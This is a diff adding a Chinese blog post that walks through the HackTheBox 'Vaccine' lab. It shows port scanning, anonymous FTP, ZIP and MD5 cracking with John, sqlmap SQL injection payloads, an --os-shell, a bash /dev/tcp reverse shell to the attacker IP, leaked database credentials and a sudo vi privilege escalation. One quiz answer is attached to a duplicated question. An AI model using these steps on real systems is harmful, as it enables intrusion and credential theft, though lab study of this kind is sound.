@@ -1,0 +1,412 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8">
+<meta name="viewport" content="width=device-width">
+<meta name="theme-color" content="#222" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#222" media="(prefers-color-scheme: dark)"><meta name="generator" content="Hexo 7.3.0">
+
+  <link rel="apple-touch-icon" sizes="180x180" href="/images/apple-touch-icon-next.png">
+  <link rel="icon" type="image/png" sizes="32x32" href="/images/favicon-32x32-next.png">
+  <link rel="icon" type="image/png" sizes="16x16" href="/images/favicon-16x16-next.png">
+  <link rel="mask-icon" href="/images/logo.svg" color="#222">
+
+<link rel="stylesheet" href="/css/main.css">
+
+
+
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/7.0.0/css/all.min.css" integrity="sha256-VHqXKFhhMxcpubYf9xiWdCiojEbY9NexQ4jh8AxbvcM=" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/animate.css/3.1.1/animate.min.css" integrity="sha256-PR7ttpcvz8qrF57fur/yAx1qXMFJeJFiA6pSzWi0OIE=" crossorigin="anonymous">
+
+<script class="next-config" data-name="main" type="application/json">{"hostname":"zyufoye.github.io","root":"/","images":"/images","scheme":"Gemini","darkmode":true,"version":"8.26.0","exturl":false,"sidebar":{"position":"left","width_expanded":320,"width_dual_column":240,"display":"post","padding":18,"offset":12},"hljswrap":true,"codeblock":{"theme":{"light":"default","dark":"stackoverflow-dark"},"prism":{"light":"prism","dark":"prism-dark"},"copy_button":{"enable":false,"style":null},"fold":{"enable":false,"height":500},"language":false},"bookmark":{"enable":false,"color":"#222","save":"auto"},"mediumzoom":false,"lazyload":false,"pangu":false,"comments":{"style":"tabs","active":null,"storage":true,"lazyload":false,"nav":null},"stickytabs":false,"motion":{"enable":true,"async":false,"duration":200,"transition":{"menu_item":"fadeInDown","post_block":"fadeIn","post_header":"fadeInDown","post_body":"fadeInDown","coll_header":"fadeInLeft","sidebar":"fadeInUp"}},"i18n":{"placeholder":"搜索...","empty":"没有找到任何搜索结果：${query}","hits_time":"找到 ${hits} 个搜索结果（用时 ${time} 毫秒）","hits":"找到 ${hits} 个搜索结果"},"path":"/search.xml","localsearch":{"enable":true,"top_n_per_article":1,"unescape":false,"preload":false}}</script><script src="/js/config.js" defer></script>
+
+    <meta name="description" content="靶场简介Vaccine渗透测试从信息收集入手，通过全面端口扫描发现目标开放了FTP、SSH和HTTP服务。利用FTP匿名登录功能成功下载了backup.zip文件，通过zip2john工具生成哈希值并使用John The Ripper破解出压缩包密码，解压后获取了网站源码。在源码审计中发现后台登录页面存在硬编码的MD5哈希值2cb42f8734ea607eefed3b70af13bbd3，通过哈希">
+<meta property="og:type" content="article">
+<meta property="og:title" content="Hackthebox-StartingPoint-Tier2-Vaccine">
+<meta property="og:url" content="https://zyufoye.github.io/2026/05/17/Hackthebox-StartingPoint-Tier2-Vaccine/index.html">
+<meta property="og:site_name" content="Aono Note">
+<meta property="og:description" content="靶场简介Vaccine渗透测试从信息收集入手，通过全面端口扫描发现目标开放了FTP、SSH和HTTP服务。利用FTP匿名登录功能成功下载了backup.zip文件，通过zip2john工具生成哈希值并使用John The Ripper破解出压缩包密码，解压后获取了网站源码。在源码审计中发现后台登录页面存在硬编码的MD5哈希值2cb42f8734ea607eefed3b70af13bbd3，通过哈希">
+<meta property="og:locale" content="zh_CN">
+<meta property="article:published_time" content="2026-05-17T14:04:09.000Z">
+<meta property="article:modified_time" content="2026-06-19T10:23:29.729Z">
+<meta property="article:author" content="Aono">
+<meta property="article:tag" content="HTB">
+<meta property="article:tag" content="Penetration Testing">
+<meta property="article:tag" content="sql-injection">
+<meta property="article:tag" content="sqlmap">
+<meta property="article:tag" content="zip2john">
+<meta name="twitter:card" content="summary">
+
+
+<link rel="canonical" href="https://zyufoye.github.io/2026/05/17/Hackthebox-StartingPoint-Tier2-Vaccine/">
+
+
+<script class="next-config" data-name="page" type="application/json">{"sidebar":"","isHome":false,"isPost":true,"lang":"zh-CN","comments":true,"permalink":"https://zyufoye.github.io/2026/05/17/Hackthebox-StartingPoint-Tier2-Vaccine/","path":"2026/05/17/Hackthebox-StartingPoint-Tier2-Vaccine/","title":"Hackthebox-StartingPoint-Tier2-Vaccine"}</script>
+
+<script class="next-config" data-name="calendar" type="application/json">""</script>
+<title>Hackthebox-StartingPoint-Tier2-Vaccine | Aono Note</title>
+  
+
+
+
+
+
+
+
+
+  
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/animejs/3.2.1/anime.min.js" integrity="sha256-XL2inqUJaslATFnHdJOi9GfQ60on8Wx1C2H8DYiN1xY=" crossorigin="anonymous" defer></script>
+<script src="/js/utils.js" defer></script><script src="/js/motion.js" defer></script><script src="/js/sidebar.js" defer></script><script src="/js/next-boot.js" defer></script>
+
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/hexo-generator-searchdb/1.5.0/search.js" integrity="sha256-xFC6PJ82SL9b3WkGjFavNiA9gm5z6UBxWPiu4CYjptg=" crossorigin="anonymous" defer></script>
+<script src="/js/third-party/search/local-search.js" defer></script>
+
+
+
+
+
+
+
+  
+  <script async src="https://busuanzi.ibruce.info/busuanzi/2.3/busuanzi.pure.mini.js"></script>
+
+
+
+
+
+  <noscript>
+    <link rel="stylesheet" href="/css/noscript.css">
+  </noscript>
+</head>
+
+<body itemscope itemtype="http://schema.org/WebPage" class="use-motion">
+  <div class="headband"></div>
+
+  <main class="main">
+    <div class="column">
+      <header class="header" itemscope itemtype="http://schema.org/WPHeader"><div class="site-brand-container">
+  <div class="site-nav-toggle">
+    <div class="toggle" aria-label="切换导航栏" role="button">
+        <span class="toggle-line"></span>
+        <span class="toggle-line"></span>
+        <span class="toggle-line"></span>
+    </div>
+  </div>
+
+  <div class="site-meta">
+
+    <a href="/" class="brand" rel="start">
+      <i class="logo-line"></i>
+      <p class="site-title">Aono Note</p>
+      <i class="logo-line"></i>
+    </a>
+      <p class="site-subtitle" itemprop="description">好记性不如烂键盘</p>
+  </div>
+
+  <div class="site-nav-right">
+    <div class="toggle popup-trigger" aria-label="搜索" role="button">
+        <i class="fa fa-search fa-fw fa-lg"></i>
+    </div>
+  </div>
+</div>
+
+
+
+<nav class="site-nav">
+  <ul class="main-menu menu"><li class="menu-item menu-item-home"><a href="/" rel="section"><i class="fa fa-home fa-fw"></i>首页</a></li><li class="menu-item menu-item-tags"><a href="/tags/" rel="section"><i class="fa fa-tags fa-fw"></i>标签</a></li><li class="menu-item menu-item-categories"><a href="/categories/" rel="section"><i class="fa fa-th fa-fw"></i>分类</a></li><li class="menu-item menu-item-archives"><a href="/archives/" rel="section"><i class="fa fa-archive fa-fw"></i>归档</a></li>
+      <li class="menu-item menu-item-search">
+        <a role="button" class="popup-trigger"><i class="fa fa-search fa-fw"></i>搜索
+        </a>
+      </li>
+  </ul>
+</nav>
+
+
+
+  <div class="search-pop-overlay">
+    <div class="popup search-popup">
+      <div class="search-header">
+        <span class="search-icon">
+          <i class="fa fa-search"></i>
+        </span>
+        <div class="search-input-container">
+          <input autocomplete="off" autocapitalize="off" maxlength="80"
+                placeholder="搜索..." spellcheck="false"
+                type="search" class="search-input">
+        </div>
+        <span class="popup-btn-close" role="button">
+          <i class="fa fa-times-circle"></i>
+        </span>
+      </div>
+      <div class="search-result-container">
+        <div class="search-result-icon">
+          <i class="fa fa-spinner fa-pulse fa-5x"></i>
+        </div>
+      </div>
+    </div>
+  </div>
+
+</header>
+        
+  
+  <aside class="sidebar">
+
+    <div class="sidebar-inner sidebar-nav-active sidebar-toc-active">
+      <ul class="sidebar-nav">
+        <li class="sidebar-nav-toc">
+          文章目录
+        </li>
+        <li class="sidebar-nav-overview">
+          站点概览
+        </li>
+      </ul>
+
+      <div class="sidebar-panel-container">
+        <!--noindex-->
+        <div class="post-toc-wrap sidebar-panel">
+            <div class="post-toc animated"><ol class="nav"><li class="nav-item nav-level-2"><a class="nav-link" href="#%E9%9D%B6%E5%9C%BA%E7%AE%80%E4%BB%8B"><span class="nav-number">1.</span> <span class="nav-text">靶场简介</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#%E9%A2%98%E7%9B%AE%E7%AD%94%E6%A1%88"><span class="nav-number">2.</span> <span class="nav-text">题目答案</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#%E8%AF%A6%E7%BB%86%E8%BF%87%E7%A8%8B%E8%AE%B0%E5%BD%95"><span class="nav-number">3.</span> <span class="nav-text">详细过程记录</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#%E7%AB%AF%E5%8F%A3%E6%89%AB%E6%8F%8F"><span class="nav-number">3.1.</span> <span class="nav-text">端口扫描</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#%E5%AF%86%E9%92%A5%E7%A0%B4%E8%A7%A3"><span class="nav-number">3.2.</span> <span class="nav-text">密钥破解</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#%E4%B8%9A%E5%8A%A1%E6%B8%97%E9%80%8F"><span class="nav-number">3.3.</span> <span class="nav-text">业务渗透</span></a></li></ol></li></ol></div>
+        </div>
+        <!--/noindex-->
+
+        <div class="site-overview-wrap sidebar-panel">
+          <div class="site-author animated" itemprop="author" itemscope itemtype="http://schema.org/Person">
+    <img class="site-author-image" itemprop="image" alt="Aono"
+      src="/uploads/kehan.jpg">
+  <p class="site-author-name" itemprop="name">Aono</p>
+  <div class="site-description" itemprop="description">专注于网络安全学习与实践的个人博客，记录AI安全、攻防技术、漏洞分析、工具使用与踩坑经验。 不生产知识，只做知识的搬运工。</div>
+</div>
+<div class="site-state-wrap animated">
+  <nav class="site-state">
+      <div class="site-state-item site-state-posts">
+        <a href="/archives/">
+          <span class="site-state-item-count">104</span>
+          <span class="site-state-item-name">日志</span>
+        </a>
+      </div>
+      <div class="site-state-item site-state-categories">
+          <a href="/categories/">
+        <span class="site-state-item-count">18</span>
+        <span class="site-state-item-name">分类</span></a>
+      </div>
+      <div class="site-state-item site-state-tags">
+          <a href="/tags/">
+        <span class="site-state-item-count">53</span>
+        <span class="site-state-item-name">标签</span></a>
+      </div>
+  </nav>
+</div>
+  <div class="links-of-author animated">
+      <span class="links-of-author-item">
+        <a href="https://github.com/zyufoye" title="GitHub → https:&#x2F;&#x2F;github.com&#x2F;zyufoye" rel="noopener me" target="_blank"><i class="fab fa-github fa-fw"></i>GitHub</a>
+      </span>
+      <span class="links-of-author-item">
+        <a href="mailto:zygoticx@163.com" title="E-Mail → mailto:zygoticx@163.com" rel="noopener me" target="_blank"><i class="fa fa-envelope fa-fw"></i>E-Mail</a>
+      </span>
+  </div>
+
+        </div>
+      </div>
+    </div>
+
+    
+  </aside>
+
+
+    </div>
+
+    <div class="main-inner post posts-expand">
+
+
+  
+
+
+<div class="post-block">
+  
+  
+
+  <article itemscope itemtype="http://schema.org/Article" class="post-content" lang="zh-CN">
+    <link itemprop="mainEntityOfPage" href="https://zyufoye.github.io/2026/05/17/Hackthebox-StartingPoint-Tier2-Vaccine/">
+
+    <span hidden itemprop="author" itemscope itemtype="http://schema.org/Person">
+      <meta itemprop="image" content="/uploads/kehan.jpg">
+      <meta itemprop="name" content="Aono">
+    </span>
+
+    <span hidden itemprop="publisher" itemscope itemtype="http://schema.org/Organization">
+      <meta itemprop="name" content="Aono Note">
+      <meta itemprop="description" content="专注于网络安全学习与实践的个人博客，记录AI安全、攻防技术、漏洞分析、工具使用与踩坑经验。 不生产知识，只做知识的搬运工。">
+    </span>
+
+    <span hidden itemprop="post" itemscope itemtype="http://schema.org/CreativeWork">
+      <meta itemprop="name" content="Hackthebox-StartingPoint-Tier2-Vaccine | Aono Note">
+      <meta itemprop="description" content="">
+    </span>
+      <header class="post-header">
+        <h1 class="post-title" itemprop="name headline">
+          Hackthebox-StartingPoint-Tier2-Vaccine
+        </h1>
+
+        <div class="post-meta-container">
+          <div class="post-meta">
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-calendar"></i>
+      </span>
+      <span class="post-meta-item-text">发表于</span>
+
+      <time title="创建时间：2026-05-17 22:04:09" itemprop="dateCreated datePublished" datetime="2026-05-17T22:04:09+08:00">2026-05-17</time>
+    </span>
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-calendar-check"></i>
+      </span>
+      <span class="post-meta-item-text">更新于</span>
+      <time title="修改时间：2026-06-19 18:23:29" itemprop="dateModified" datetime="2026-06-19T18:23:29+08:00">2026-06-19</time>
+    </span>
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-folder"></i>
+      </span>
+      <span class="post-meta-item-text">分类于</span>
+        <span itemprop="about" itemscope itemtype="http://schema.org/Thing">
+          <a href="/categories/HTB/" itemprop="url" rel="index"><span itemprop="name">HTB</span></a>
+        </span>
+    </span>
+
+  
+    <span class="post-meta-item" title="阅读次数" id="busuanzi_container_page_pv">
+      <span class="post-meta-item-icon">
+        <i class="far fa-eye"></i>
+      </span>
+      <span class="post-meta-item-text">阅读次数：</span>
+      <span id="busuanzi_value_page_pv"></span>
+    </span>
+</div>
+
+        </div>
+      </header>
+
+    
+    
+    
+    <div class="post-body" itemprop="articleBody"><h2 id="靶场简介"><a href="#靶场简介" class="headerlink" title="靶场简介"></a>靶场简介</h2><p>Vaccine渗透测试从信息收集入手，通过全面端口扫描发现目标开放了FTP、SSH和HTTP服务。利用FTP匿名登录功能成功下载了backup.zip文件，通过zip2john工具生成哈希值并使用John The Ripper破解出压缩包密码，解压后获取了网站源码。在源码审计中发现后台登录页面存在硬编码的MD5哈希值2cb42f8734ea607eefed3b70af13bbd3，通过哈希破解得到管理员密码qwerty789，成功登录后台管理系统。登录后获取会话Cookie，利用dashboard.php页面中的SQL注入漏洞，使用sqlmap的—os-shell参数成功获取了PostgreSQL数据库服务器权限。在Shell中进一步信息收集，从dashboard.php源码挖掘出数据库连接凭证postgres:P@s5w0rd!。由于sqlmap的OS Shell稳定性较差，改用SSH登录PostgreSQL用户获得稳定交互式终端。最后通过sudo -l发现当前用户具有以root权限执行/bin/vi /etc/postgresql/11/main/pg_hba.conf的权限，利用vi编辑器的:set shell=/bin/sh和:shell命令实现权限提升，成功获取root权限并读取最终flag。整个攻击链路涵盖了FTP匿名访问、ZIP密码破解、源码审计、MD5哈希破解、SQL注入获取Shell、数据库凭证泄露、SSH登录以及sudo配置不当导致的vi提权等多个环节，充分展示了Web应用安全配置不当和权限管理疏忽所带来的严重风险。</p>
+<h2 id="题目答案"><a href="#题目答案" class="headerlink" title="题目答案"></a>题目答案</h2><p>Besides SSH and HTTP, what other service is hosted on this box? ftp<br>This service can be configured to allow login with any password for specific username. What is that username? anonymous<br>What is the name of the file downloaded over this service? backup.zip<br>What script comes with the John The Ripper toolset and generates a hash from a password protected zip archive in a format to allow for cracking attempts? zip2john<br>What script comes with the John The Ripper toolset and generates a hash from a password protected zip archive in a format to allow for cracking attempts? qwerty789<br>What option can be passed to sqlmap to try to get command execution via the sql injection? —os-shell<br>What program can the postgres user run as root using sudo? vi</p>
+<h2 id="详细过程记录"><a href="#详细过程记录" class="headerlink" title="详细过程记录"></a>详细过程记录</h2><h3 id="端口扫描"><a href="#端口扫描" class="headerlink" title="端口扫描"></a>端口扫描</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">sudo</span> nmap -p- --min-rate 5000 10.129.136.98</span><br><span class="line">PORT      STATE    SERVICE</span><br><span class="line">21/tcp    open     ftp</span><br><span class="line">22/tcp    open     ssh</span><br><span class="line">80/tcp    open     http</span><br><span class="line">2980/tcp  filtered wimd</span><br><span class="line">37659/tcp filtered unknown</span><br><span class="line"></span><br><span class="line">ftp 10.129.136.98</span><br><span class="line">Connected to 10.129.136.98.</span><br><span class="line">220 (vsFTPd 3.0.3)</span><br><span class="line">Name (10.129.136.98:zyu): anonymous</span><br><span class="line">331 Please specify the password.</span><br><span class="line">Password:</span><br><span class="line">230 Login successful.</span><br><span class="line">Remote system <span class="built_in">type</span> is UNIX.</span><br><span class="line">Using binary mode to transfer files.</span><br><span class="line">ftp&gt; <span class="built_in">dir</span></span><br><span class="line">229 Entering Extended Passive Mode (|||10522|)</span><br><span class="line">150 Here comes the directory listing.</span><br><span class="line">-rwxr-xr-x    1 0        0            2533 Apr 13  2021 backup.zip</span><br><span class="line">226 Directory send OK.</span><br></pre></td></tr></table></figure>
+<h3 id="密钥破解"><a href="#密钥破解" class="headerlink" title="密钥破解"></a>密钥破解</h3><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br></pre></td><td class="code"><pre><span class="line">zip2john backup.zip &gt; hash.txt</span><br><span class="line"></span><br><span class="line">john hash.txt</span><br><span class="line">Using default input encoding: UTF-8</span><br><span class="line">Loaded 1 password <span class="built_in">hash</span> (PKZIP [32/64])</span><br><span class="line">Will run 4 OpenMP threads</span><br><span class="line">Proceeding with single, rules:Single</span><br><span class="line">Press <span class="string">&#x27;q&#x27;</span> or Ctrl-C to abort, almost any other key <span class="keyword">for</span> status</span><br><span class="line">Almost <span class="keyword">done</span>: Processing the remaining buffered candidate passwords, <span class="keyword">if</span> any.</span><br><span class="line">Proceeding with wordlist:/usr/share/john/password.lst</span><br><span class="line">741852963        (backup.zip)</span><br><span class="line">1g 0:00:00:00 DONE 2/3 (2026-05-17 09:56) 5.555g/s 426805p/s 426805c/s 426805C/s 123456..ferrises</span><br><span class="line">Use the <span class="string">&quot;--show&quot;</span> option to display all of the cracked passwords reliably</span><br><span class="line">Session completed.</span><br><span class="line"></span><br><span class="line">john hash.txt --show</span><br><span class="line">backup.zip:741852963::backup.zip:style.css, index.php:backup.zip</span><br><span class="line"></span><br><span class="line">1 password <span class="built_in">hash</span> cracked, 0 left</span><br><span class="line"></span><br></pre></td></tr></table></figure>
+<h3 id="业务渗透"><a href="#业务渗透" class="headerlink" title="业务渗透"></a>业务渗透</h3><p>index.php关键代码如下：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span></span><br><span class="line">  <span class="title function_ invoke__">session_start</span>();</span><br><span class="line"><span class="keyword">if</span>(<span class="keyword">isset</span>(<span class="variable">$_POST</span>[<span class="string">&#x27;username&#x27;</span>]) &amp;&amp; <span class="keyword">isset</span>(<span class="variable">$_POST</span>[<span class="string">&#x27;password&#x27;</span>])) &#123;</span><br><span class="line">  <span class="keyword">if</span>(<span class="variable">$_POST</span>[<span class="string">&#x27;username&#x27;</span>] === <span class="string">&#x27;admin&#x27;</span> &amp;&amp; <span class="title function_ invoke__">md5</span>(<span class="variable">$_POST</span>[<span class="string">&#x27;password&#x27;</span>]) === <span class="string">&quot;2cb42f8734ea607eefed3b70af13bbd3&quot;</span>) &#123;</span><br><span class="line">    <span class="variable">$_SESSION</span>[<span class="string">&#x27;login&#x27;</span>] = <span class="string">&quot;true&quot;</span>;</span><br><span class="line">    <span class="title function_ invoke__">header</span>(<span class="string">&quot;Location: dashboard.php&quot;</span>);</span><br><span class="line">  &#125;</span><br><span class="line">&#125;</span><br><span class="line">  <span class="meta">?&gt;</span></span><br><span class="line"></span><br></pre></td></tr></table></figure>
+<p>破解md5值 2cb42f8734ea607eefed3b70af13bbd3 qwerty789</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">echo</span> <span class="string">&quot;2cb42f8734ea607eefed3b70af13bbd3&quot;</span> &gt; hash.txt</span><br><span class="line">john --format=raw-md5 --wordlist=/usr/share/wordlists/rockyou.txt hash.txt</span><br></pre></td></tr></table></figure>
+<p>登录网站后台：<a target="_blank" rel="noopener" href="http://10.129.138.97/dashboard.php，发现有一个搜索框，搜索框中输入内容可以进行搜索，输入内容会直接嵌入到URL中：http://10.129.138.97/dashboard.php?search=123，测试sql注入：">http://10.129.138.97/dashboard.php，发现有一个搜索框，搜索框中输入内容可以进行搜索，输入内容会直接嵌入到URL中：http://10.129.138.97/dashboard.php?search=123，测试sql注入：</a><br><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br></pre></td><td class="code"><pre><span class="line">sqlmap -u <span class="string">&quot;http://10.129.138.97/dashboard.php?search=test&quot;</span> --cookie=<span class="string">&quot;PHPSESSID=10gh5765qtgokqb0al9016ntct&quot;</span> --batch --dbs</span><br><span class="line"></span><br><span class="line">sqlmap -u <span class="string">&quot;http://10.129.138.97/dashboard.php?search=test&quot;</span> --cookie=<span class="string">&quot;PHPSESSID=10gh5765qtgokqb0al9016ntct&quot;</span> --os-shell</span><br><span class="line">        ___</span><br><span class="line">       __H__</span><br><span class="line"> ___ ___[<span class="string">&quot;]_____ ___ ___  &#123;1.9.2#stable&#125;</span></span><br><span class="line"><span class="string">|_ -| . [&#x27;]     | .&#x27;| . |</span></span><br><span class="line"><span class="string">|___|_  [,]_|_|_|__,|  _|</span></span><br><span class="line"><span class="string">      |_|V...       |_|   https://sqlmap.org</span></span><br><span class="line"><span class="string"></span></span><br><span class="line"><span class="string">[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user&#x27;s responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program</span></span><br><span class="line"><span class="string"></span></span><br><span class="line"><span class="string">[*] starting @ 10:31:33 /2026-05-18/</span></span><br><span class="line"><span class="string"></span></span><br><span class="line"><span class="string">[10:31:33] [INFO] resuming back-end DBMS &#x27;postgresql&#x27;</span></span><br><span class="line"><span class="string">[10:31:33] [INFO] testing connection to the target URL</span></span><br><span class="line"><span class="string">sqlmap resumed the following injection point(s) from stored session:</span></span><br><span class="line"><span class="string">---</span></span><br><span class="line"><span class="string">Parameter: search (GET)</span></span><br><span class="line"><span class="string">    Type: stacked queries</span></span><br><span class="line"><span class="string">    Title: PostgreSQL &gt; 8.1 stacked queries (comment)</span></span><br><span class="line"><span class="string">    Payload: search=test&#x27;;SELECT PG_SLEEP(5)--</span></span><br><span class="line"><span class="string"></span></span><br><span class="line"><span class="string">    Type: UNION query</span></span><br><span class="line"><span class="string">    Title: Generic UNION query (NULL) - 5 columns</span></span><br><span class="line"><span class="string">    Payload: search=test&#x27; UNION ALL SELECT NULL,NULL,NULL,NULL,(CHR(113)||CHR(112)||CHR(122)||CHR(122)||CHR(113))||(CHR(111)||CHR(81)||CHR(115)||CHR(81)||CHR(87)||CHR(89)||CHR(74)||CHR(107)||CHR(114)||CHR(80)||CHR(113)||CHR(117)||CHR(116)||CHR(66)||CHR(65)||CHR(88)||CHR(100)||CHR(106)||CHR(83)||CHR(110)||CHR(69)||CHR(114)||CHR(67)||CHR(122)||CHR(115)||CHR(118)||CHR(75)||CHR(112)||CHR(87)||CHR(71)||CHR(109)||CHR(69)||CHR(117)||CHR(113)||CHR(113)||CHR(71)||CHR(101)||CHR(87)||CHR(120)||CHR(100))||(CHR(113)||CHR(107)||CHR(113)||CHR(106)||CHR(113))-- DDLZ</span></span><br><span class="line"><span class="string">---</span></span><br><span class="line"><span class="string">[10:31:34] [INFO] the back-end DBMS is PostgreSQL</span></span><br><span class="line"><span class="string">web server operating system: Linux Ubuntu 20.10 or 19.10 or 20.04 (focal or eoan)</span></span><br><span class="line"><span class="string">web application technology: Apache 2.4.41</span></span><br><span class="line"><span class="string">back-end DBMS: PostgreSQL</span></span><br><span class="line"><span class="string">[10:31:34] [INFO] fingerprinting the back-end DBMS operating system</span></span><br><span class="line"><span class="string">[10:31:37] [INFO] the back-end DBMS operating system is Linux</span></span><br><span class="line"><span class="string">[10:31:37] [INFO] testing if current user is DBA</span></span><br><span class="line"><span class="string">[10:31:39] [INFO] going to use &#x27;COPY ... FROM PROGRAM ...&#x27; command execution</span></span><br><span class="line"><span class="string">[10:31:39] [INFO] calling Linux OS shell. To quit type &#x27;x&#x27; or &#x27;q&#x27; and press ENTER</span></span><br><span class="line"><span class="string">os-shell&gt;bash -c &quot;</span>bash -i &gt;&amp; /dev/tcp/10.10.14.92/4321 0&gt;&amp;1<span class="string">&quot;</span></span><br><span class="line"><span class="string">do you want to retrieve the command standard output? [Y/n/a] n</span></span><br><span class="line"><span class="string"></span></span><br></pre></td></tr></table></figure><br>在另外一个终端：<br><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">nc -nvlp 4321</span><br><span class="line">listening on [any] 4321 ...</span><br><span class="line">connect to [10.10.14.92] from (UNKNOWN) [10.129.138.97] 34444</span><br><span class="line">bash: cannot set terminal process group (1831): Inappropriate ioctl for device</span><br><span class="line">bash: no job control in this shell</span><br><span class="line">postgres@vaccine:/var/lib/postgresql/11/main$</span><br></pre></td></tr></table></figure><br>登录网站后台管理页面后，记录一下cookie，便于后续的sql注入，cookie是PHPSESSID=8i8n7b6hq5suq87icdso9tpkj4</p>
+<p>然后是使用sqlmap获取shell</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">sqlmap -u <span class="string">&#x27;http://10.129.95.174/dashboard.php?search=1&#x27;</span> --cookie=<span class="string">&quot;PHPSESSID=8i8n7b6hq5suq87icdso9tpkj4&quot;</span> --os-shell</span><br><span class="line"></span><br><span class="line">os-shell&gt; <span class="built_in">id</span></span><br><span class="line"><span class="keyword">do</span> you want to retrieve the <span class="built_in">command</span> standard output? [Y/n/a] Y</span><br><span class="line">[05:17:04] [INFO] retrieved: <span class="string">&#x27;uid=111(postgres) gid=117(postgres) groups=117(postgres),116(ssl-cert)&#x27;</span></span><br><span class="line"><span class="built_in">command</span> standard output: <span class="string">&#x27;uid=111(postgres) gid=117(postgres) groups=117(postgres),116(ssl-cert)&#x27;</span></span><br><span class="line"></span><br></pre></td></tr></table></figure>
+<p>获取稳定shell</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 让目标服务器主动连接到你本地的监听端口，给你一个远程Shell</span></span><br><span class="line">bash -c <span class="string">&quot;bash -i &gt;&amp; /dev/tcp/10.10.17.124/4443 0&gt;&amp;1&quot;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 把受限的、不稳定的Shell升级为功能完整的交互式终端</span></span><br><span class="line">python3 -c <span class="string">&#x27;import pty;pty.spawn(&quot;/bin/bash&quot;)&#x27;</span></span><br><span class="line"></span><br><span class="line">nv -nvlp 4443</span><br></pre></td></tr></table></figure>
+<p>在/var/www/html/的dashboard.php中找到了连接数据库的账号密码：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">try &#123;</span><br><span class="line">  <span class="variable">$conn</span> = pg_connect(<span class="string">&quot;host=localhost port=5432 dbname=carsdb user=postgres password=P@s5w0rd!&quot;</span>);</span><br><span class="line">&#125;</span><br><span class="line"></span><br></pre></td></tr></table></figure>
+<p>用户名：postgres</p>
+<p>密码：P@s5w0rd!</p>
